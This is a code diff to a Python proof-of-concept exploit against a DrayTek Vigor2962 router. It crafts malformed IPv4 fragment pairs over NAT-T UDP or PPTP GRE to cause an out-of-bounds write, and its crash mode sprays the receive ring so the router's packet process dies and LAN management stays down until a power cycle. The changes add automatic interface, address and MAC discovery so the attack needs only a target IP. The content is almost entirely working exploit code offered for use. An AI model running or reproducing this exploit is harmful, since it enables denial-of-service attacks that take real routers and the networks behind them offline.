@@ -9,8 +9,13 @@ Two default-config WAN entry points reach the same rebuild function:
   * natt - IPv4 proto 17, UDP dst port 4500 (NAT-T; no IPsec SA required)
   * gre  - IPv4 proto 47 with GRE protocol 0x880b (PPTP GRE payload)
 
-No administrator session, VPN configuration, or PPTP session is required.
-Raw L2 frame injection requires root/CAP_NET_RAW on the WAN-side validation host.
+Quick start (run on the WAN-side validation host as root):
+    python3 poc_natt_crash.py 192.168.8.105
+    python3 poc_gre_crash.py  192.168.8.105
+
+Only the target WAN IPv4 address is required. The WAN interface, source IPv4
+address and target MAC are discovered automatically (route lookup, neighbour
+table, ARP); use --iface/--src-ip/--src-mac/--dst-mac only to override them.
 """
 
 import argparse
@@ -19,15 +24,9 @@ import random
 import socket
 import struct
 import subprocess
-import sys
 import threading
 import time
 
-DEFAULT_IFACE = "enp5s0"
-DEFAULT_DST_IP = "192.168.8.105"
-DEFAULT_SRC_IP = "192.168.8.102"
-DEFAULT_DST_MAC = "14:49:bc:a3:c4:a1"
-DEFAULT_SPRAY_SRC_IP = "192.168.8.160"
 ENTRY_PROTO = {"natt": 17, "gre": 47}
 
 # Buffer geometry observed on 4.4.6.4:
@@ -37,6 +36,12 @@ ENTRY_PROTO = {"natt": 17, "gre": 47}
 DATA_OFF = 208
 DATA_ROOM = 0x880
 OOB_START = DATA_OFF + 20 + (DATA_ROOM - DATA_OFF - 20)  # 2176
+
+# Placeholders used only when --print-only cannot detect the environment.
+FALLBACK_IFACE = "enp5s0"
+FALLBACK_SRC_IP = "192.168.8.102"
+FALLBACK_DST_MAC = "02:00:00:00:00:02"
+FALLBACK_SRC_MAC = "02:00:00:00:00:01"
 
 # Exact geometry used by each trigger mode.  All offsets are relative to head.
 GEOMETRY = {
@@ -123,7 +128,13 @@ def checksum(data: bytes) -> int:
 
 
 def mac_bytes(text: str) -> bytes:
-    return bytes.fromhex(text.replace(":", "").replace("-", ""))
+    try:
+        raw = bytes.fromhex(text.replace(":", "").replace("-", ""))
+    except ValueError as exc:
+        raise SystemExit(f"[-] Invalid MAC address: {text}") from exc
+    if len(raw) != 6:
+        raise SystemExit(f"[-] Invalid MAC address: {text}")
+    return raw
 
 
 def interface_mac(iface: str) -> str:
@@ -135,20 +146,177 @@ def interface_mac(iface: str) -> str:
         raise SystemExit(f"[-] Cannot read source MAC for {iface}: {exc}; pass --src-mac") from exc
 
 
+def _ip_command(args):
+    """Run `ip -o ...`, falling back to `ip ...`; return stdout or None."""
+    for prefix in (["ip", "-o"], ["ip"]):
+        try:
+            out = subprocess.check_output(prefix + args, stderr=subprocess.DEVNULL,
+                                          text=True, timeout=3)
+            return out
+        except Exception:
+            continue
+    return None
+
+
+def route_lookup(dst_ip: str):
+    """Return (dev, src_ip) for dst_ip from the local routing table."""
+    out = _ip_command(["route", "get", dst_ip])
+    if not out:
+        return None, None
+    tokens = out.split()
+    dev = src = None
+    for i, tok in enumerate(tokens[:-1]):
+        if tok == "dev":
+            dev = tokens[i + 1]
+        elif tok == "src":
+            src = tokens[i + 1]
+    return dev, src
+
+
+def neighbor_lookup(dst_ip: str, iface: str):
+    """Return target MAC from the local neighbour table, if present."""
+    out = _ip_command(["neigh", "show"])
+    if not out:
+        return None
+    for line in out.splitlines():
+        parts = line.split()
+        if not parts or parts[0] != dst_ip:
+            continue
+        if "dev" in parts and "lladdr" in parts:
+            try:
+                if parts[parts.index("dev") + 1] != iface:
+                    continue
+            except IndexError:
+                pass
+            try:
+                return parts[parts.index("lladdr") + 1]
+            except IndexError:
+                pass
+    return None
+
+
+def arp_resolve(iface: str, dst_ip: str, src_mac: str, src_ip: str, timeout: float = 2.0):
+    """Send an ARP request on iface and return the target's MAC, or None."""
+    probe = socket.socket(socket.AF_PACKET, socket.SOCK_RAW, socket.htons(0x0806))
+    try:
+        probe.bind((iface, 0))
+        probe.settimeout(0.25)
+        arp = struct.pack("!HHBBH6s4s6s4s", 1, 0x0800, 6, 4, 1,
+                          mac_bytes(src_mac), socket.inet_aton(src_ip),
+                          b"\0" * 6, socket.inet_aton(dst_ip))
+        frame = b"\xff" * 6 + mac_bytes(src_mac) + b"\x08\x06" + arp
+        probe.send(frame)
+        deadline = time.time() + timeout
+        while time.time() < deadline:
+            try:
+                reply, _ = probe.recvfrom(2048)
+            except socket.timeout:
+                continue
+            if len(reply) < 42 or reply[12:14] != b"\x08\x06":
+                continue
+            htype, ptype, hlen, plen, oper = struct.unpack("!HHBBH", reply[14:22])
+            if htype != 1 or ptype != 0x0800 or oper != 2:
+                continue
+            sender_mac = reply[22:28]
+            sender_ip = reply[28:32]
+            if sender_ip == socket.inet_aton(dst_ip):
+                return ":".join(f"{b:02x}" for b in sender_mac)
+    finally:
+        probe.close()
+    return None
+
+
+def derive_spray_ip(src_ip: str, dst_ip: str) -> str:
+    """Pick a same-subnet source IPv4 for benign RX-rotation frames."""
+    parts = src_ip.split(".")
+    if len(parts) != 4:
+        return src_ip
+    try:
+        last = int(parts[3])
+        base = ".".join(parts[:3])
+    except ValueError:
+        return src_ip
+    for delta in (58, 68, 78, 88, 98, 108, 118, 128, 138, 148, 158, 168, 178, 188, 198, 208, 218, 228, 238):
+        cand = f"{base}.{((last + delta - 1) % 254) + 1}"
+        if cand not in (src_ip, dst_ip):
+            return cand
+    return src_ip
+
+
+def resolve_target(args, need_arp: bool) -> None:
+    """Populate iface/src IP/MAC/target MAC from a single target WAN IP."""
+    try:
+        socket.inet_aton(args.target_ip)
+    except OSError as exc:
+        raise SystemExit(f"[-] Invalid target WAN IPv4 address: {args.target_ip}") from exc
+
+    route_dev = route_src = None
+    if not args.iface or not args.src_ip:
+        route_dev, route_src = route_lookup(args.target_ip)
+
+    iface = args.iface or route_dev
+    src_ip = args.src_ip or route_src
+    placeholder = False
+    if not iface:
+        if args.print_only:
+            iface = FALLBACK_IFACE
+            placeholder = True
+        else:
+            raise SystemExit("[-] Cannot determine WAN interface from route; pass --iface")
+    if not src_ip:
+        if args.print_only:
+            src_ip = FALLBACK_SRC_IP
+            placeholder = True
+        else:
+            raise SystemExit("[-] Cannot determine source IPv4 from route; pass --src-ip")
+
+    if not os.path.exists(f"/sys/class/net/{iface}"):
+        if args.print_only:
+            placeholder = True
+        else:
+            raise SystemExit(f"[-] Interface {iface} not found; pass --iface")
+
+    src_mac = args.src_mac
+    if not src_mac:
+        try:
+            src_mac = interface_mac(iface)
+        except SystemExit:
+            if args.print_only:
+                src_mac = FALLBACK_SRC_MAC
+                placeholder = True
+            else:
+                raise
+
+    dst_mac = args.dst_mac
+    if not dst_mac:
+        dst_mac = neighbor_lookup(args.target_ip, iface)
+    if not dst_mac and need_arp and not placeholder:
+        print(f"[*] Resolving {args.target_ip} MAC via ARP on {iface} ...", flush=True)
+        dst_mac = arp_resolve(iface, args.target_ip, src_mac, src_ip)
+    if not dst_mac:
+        if args.print_only:
+            dst_mac = FALLBACK_DST_MAC
+            placeholder = True
+        else:
+            raise SystemExit("[-] Could not resolve target WAN MAC; check L2 connectivity or pass --dst-mac")
+
+    for value in (src_mac, dst_mac):
+        mac_bytes(value)
+    args.iface = iface
+    args.src_ip = src_ip
+    args.src_mac = src_mac
+    args.dst_mac = dst_mac
+    args.placeholder = placeholder
+    suffix = " (placeholder values for --print-only)" if placeholder else ""
+    print(f"[*] target={args.target_ip} iface={iface} src={src_ip} dst_mac={dst_mac}{suffix}", flush=True)
+
+
 def build_ipv4(total: int, ident: int, frag: int, proto: int, payload: bytes,
                src_ip: str, dst_ip: str) -> bytes:
     hdr = struct.pack("!BBHHHBBH4s4s", 0x45, 0, total, ident, frag, 64, proto, 0,
                       socket.inet_aton(src_ip), socket.inet_aton(dst_ip))
     hdr = hdr[:10] + struct.pack("!H", checksum(hdr)) + hdr[12:]
     return hdr + payload
-
-
-def enter_values(args):
-    if not args.src_mac:
-        args.src_mac = interface_mac(args.iface)
-    if not args.dst_mac:
-        raise SystemExit("[-] --dst-mac is required (target WAN MAC address)")
-    return mac_bytes(args.dst_mac), mac_bytes(args.src_mac)
 
 
 def ethernet(dst_mac: bytes, src_mac: bytes, payload: bytes) -> bytes:
@@ -163,7 +331,7 @@ def build_fragments(entry: str, mode: str, args, marker: str, ident: int):
         raise ValueError(f"unknown mode {mode}")
     g = GEOMETRY[mode]
     proto = ENTRY_PROTO[entry]
-    dmac, smac = enter_values(args)
+    dmac, smac = mac_bytes(args.dst_mac), mac_bytes(args.src_mac)
     payload_len = 1500 - 14 - 20
 
     if mode == "precise":
@@ -240,9 +408,9 @@ def build_fragments(entry: str, mode: str, args, marker: str, ident: int):
         first_payload = b"\x20\x01\x88\x0b" + b"A" * (frame1_payload_len - 4)
 
     f1 = ethernet(dmac, smac, build_ipv4(T1, ident, 0x2000, proto, first_payload,
-                                         args.src_ip, args.dst_ip))
+                                         args.src_ip, args.target_ip))
     f2 = ethernet(dmac, smac, build_ipv4(second_total, ident, first_end // 8, proto,
-                                         second_payload, args.src_ip, args.dst_ip))
+                                         second_payload, args.src_ip, args.target_ip))
     if len(f1) > 1514 or len(f2) > 1514:
         raise ValueError("fragment frame exceeds Ethernet MTU")
 
@@ -276,18 +444,20 @@ def print_geometry(info):
 
 
 def add_frame_args(p):
-    p.add_argument("iface", nargs="?", default=DEFAULT_IFACE,
-                   help="WAN-side raw Ethernet interface (default: enp5s0)")
-    p.add_argument("--src-ip", default=DEFAULT_SRC_IP, help="fragment source IPv4")
-    p.add_argument("--dst-ip", default=DEFAULT_DST_IP, help="target WAN IPv4")
-    p.add_argument("--dst-mac", default=DEFAULT_DST_MAC,
-                   help="target WAN MAC (replace for your device)")
+    p.add_argument("target_ip", metavar="TARGET_WAN_IP",
+                   help="target WAN IPv4 address (for example 192.168.8.105)")
+    p.add_argument("--iface", default=None,
+                   help="WAN-side raw Ethernet interface; auto-detected from route if omitted")
+    p.add_argument("--src-ip", default=None,
+                   help="source IPv4 address; auto-detected from route if omitted")
     p.add_argument("--src-mac", default=None,
                    help="source MAC; defaults to the interface MAC")
+    p.add_argument("--dst-mac", default=None,
+                   help="target WAN MAC; auto-resolved via neighbour/ARP if omitted")
     p.add_argument("--ident", type=lambda x: int(x, 0), default=None,
                    help="IPv4 identification (default: random)")
     p.add_argument("--print-only", action="store_true",
-                   help="print frame geometry without sending")
+                   help="print geometry/plan without sending anything")
     return p
 
 
@@ -315,6 +485,7 @@ def run_precise(entry: str):
                         help="fully controlled OOB bytes, 1..1462 (default: 1462)")
     parser.add_argument("--marker", default=f"{entry.upper()}_OOB_START!")
     args = parser.parse_args()
+    resolve_target(args, need_arp=not args.print_only)
     ident = identity(args)
     f1, f2, info = build_fragments(entry, "precise", args, args.marker, ident)
     print("[*] One IPv4 datagram, two fragments; controlled precise OOB geometry:")
@@ -335,6 +506,7 @@ def run_max(entry: str):
                         help="maxlen: L=65515; maxctrl: max write reach; large: historical wrap")
     parser.add_argument("--marker", default=f"{entry.upper()}_MAX_OOB!")
     args = parser.parse_args()
+    resolve_target(args, need_arp=not args.print_only)
     ident = identity(args)
     f1, f2, info = build_fragments(entry, args.mode, args, args.marker, ident)
     print("[*] One IPv4 datagram, two fragments; uint16-wrap OOB geometry:")
@@ -345,7 +517,7 @@ def run_max(entry: str):
     send_pair(args.iface, f1, f2)
     print("[+] Sent one uint16-wrap OOB datagram")
     print("[*] A single idle datagram may only cause a transient WAN DoS; "
-          "use the crash script for the in-flight-TX single-datagram crash.")
+          "use poc_natt_crash.py / poc_gre_crash.py for the single-datagram crash.")
 
 
 def sink_thread(port: int, seconds: float, stop: threading.Event, stats: dict):
@@ -364,6 +536,14 @@ def sink_thread(port: int, seconds: float, stop: threading.Event, stats: dict):
     s.close()
 
 
+def _netns_list():
+    try:
+        return subprocess.check_output(["ip", "netns", "list"], text=True,
+                                       stderr=subprocess.DEVNULL, timeout=3)
+    except Exception:
+        return None
+
+
 def run_crash(entry: str):
     parser = argparse.ArgumentParser(
         description=f"Vigor2962 MUSDK {entry.upper()} entry: single-script, "
@@ -371,46 +551,55 @@ def run_crash(entry: str):
     add_frame_args(parser)
     parser.add_argument("--mode", choices=["maxctrl", "maxlen", "large"], default="maxctrl",
                         help="OOB trigger geometry (default: maxctrl, maximum write reach)")
-    parser.add_argument("--marker", default=f"MAX_{entry.upper()}_OOB!")
-    parser.add_argument("--trigger-src-ip", default=None,
-                        help="source IPv4 for the single OOB datagram (default: --src-ip)")
-    parser.add_argument("--spray-src-ip", default=DEFAULT_SPRAY_SRC_IP,
-                        help="source IPv4 for benign WAN RX ring-rotation frames")
+    parser.add_argument("--marker", default=None)
     parser.add_argument("--lan-netns", default="lancli",
-                        help="local netns holding the LAN-side client interface")
-    parser.add_argument("--lan-dst", default=DEFAULT_SRC_IP,
-                        help="WAN-side destination for normal LAN->WAN forwarding load")
+                        help="local netns holding the LAN-side normal load client (default: lancli)")
+    parser.add_argument("--lan-dst", default=None,
+                        help="WAN-side destination of the normal LAN->WAN load (default: auto source IP)")
     parser.add_argument("--lan-port", type=int, default=9999)
     parser.add_argument("--lan-duration", type=float, default=4.0)
     parser.add_argument("--lan-threads", type=int, default=2)
     parser.add_argument("--rx-spray", type=int, default=3000,
                         help="benign WAN RX UDP frames used to rotate the RX ring")
+    parser.add_argument("--spray-src-ip", default=None,
+                        help="source IPv4 for benign RX rotation (default: derived from source IP)")
     parser.add_argument("--pre-delay", type=float, default=0.5)
     parser.add_argument("--after-spray-delay", type=float, default=0.15)
     parser.add_argument("--post-delay", type=float, default=1.5)
     parser.add_argument("--no-lan-load", action="store_true",
-                        help="do not start the LAN-side load; run it externally instead")
+                        help="do not start the LAN-side load; run normal LAN->WAN load externally")
     parser.add_argument("--lan-python", default="python3")
     args = parser.parse_args()
-    if args.trigger_src_ip is None:
-        args.trigger_src_ip = args.src_ip
-    trigger_src = args.trigger_src_ip
+    if args.marker is None:
+        args.marker = f"MAX_{entry.upper()}_OOB!"
+
+    resolve_target(args, need_arp=not args.print_only)
+    if args.spray_src_ip is None:
+        args.spray_src_ip = derive_spray_ip(args.src_ip, args.target_ip)
+    if args.lan_dst is None:
+        args.lan_dst = args.src_ip
     ident = identity(args)
-    # Use the trigger source IP for frame construction.
-    orig_src_ip = args.src_ip
-    args.src_ip = trigger_src
     f1, f2, info = build_fragments(entry, args.mode, args, args.marker, ident)
-    args.src_ip = orig_src_ip
+
     print("[*] Single-script crash plan:")
     print_geometry(info)
-    print(f"[*] trigger_src_ip={trigger_src} spray_src_ip={args.spray_src_ip} "
-          f"rx_spray={args.rx_spray} lan_netns={args.lan_netns} "
-          f"lan_dst={args.lan_dst}:{args.lan_port} lan_threads={args.lan_threads}")
-    print("[*] In-flight TX mbufs are created by normal default-config LAN->WAN forwarding; "
-          "RX rotation makes the trigger's first-fragment mbuf adjacent to active TX mbufs.")
+    print(f"[*] LAN load: netns={args.lan_netns} dst={args.lan_dst}:{args.lan_port}"
+          + (" (disabled; external load required)" if args.no_lan_load else ""))
+    print(f"[*] WAN RX rotation: {args.rx_spray} benign frames from {args.spray_src_ip}; "
+          f"trigger: ONE {entry.upper()} {args.mode} OOB datagram")
+    print("[*] In-flight TX mbufs are created by normal LAN->WAN forwarding traffic; "
+          "the OOB trigger itself is sent once.")
     if args.print_only:
         print("[*] --print-only: nothing sent, no LAN load started")
         return
+
+    if not args.no_lan_load:
+        nets = _netns_list()
+        if nets is None or args.lan_netns not in nets.split():
+            print(f"[-] netns '{args.lan_netns}' not found. Prepare the LAN client once "
+                  f"(README section 5.2), or run with --no-lan-load and generate normal "
+                  f"LAN->WAN forwarding load externally.")
+            raise SystemExit(2)
 
     stats = {"rx_pkts": 0, "rx_bytes": 0}
     stop = threading.Event()
@@ -437,14 +626,14 @@ def run_crash(entry: str):
     sock = socket.socket(socket.AF_PACKET, socket.SOCK_RAW, socket.htons(3))
     sock.bind((args.iface, 0))
     # A) Rotate the WAN RX ring with benign UDP frames (payload 'Q'), no OOB.
-    dmac, smac = enter_values(args)
+    dmac, smac = mac_bytes(args.dst_mac), mac_bytes(args.src_mac)
     q_payload = b"Q" * 1400
     for i in range(args.rx_spray):
         udp_len = 8 + len(q_payload)
         udp = struct.pack("!HHHH", 40000 + (i % 20000), 40001, udp_len, 0) + q_payload
         frame = ethernet(dmac, smac,
                          build_ipv4(20 + udp_len, 0x6000 + (i & 0xfff), 0, 17,
-                                    udp, args.spray_src_ip, args.dst_ip))
+                                    udp, args.spray_src_ip, args.target_ip))
         try:
             sock.send(frame)
         except OSError:
@@ -469,8 +658,8 @@ def run_crash(entry: str):
     if not args.no_lan_load:
         print(f"[+] LAN->WAN normal forwarded load received: "
               f"{stats['rx_pkts']} packets / {stats['rx_bytes']} bytes")
-    print("[!] If the crash triggered, dray_dpdk dies with SIGSEGV at PC=0x7af300 "
-          "(ldrh w0,[x20,#18]) and LAN management goes down; recover with a power cycle.")
+    print("[+] Done. Expected on success: dray_dpdk 'Process Die' in "
+          "errorDetectedTimeLog, LAN unreachable; power-cycle to recover.")
 
 
 __all__ = ["build_fragments", "run_precise", "run_max", "run_crash"]
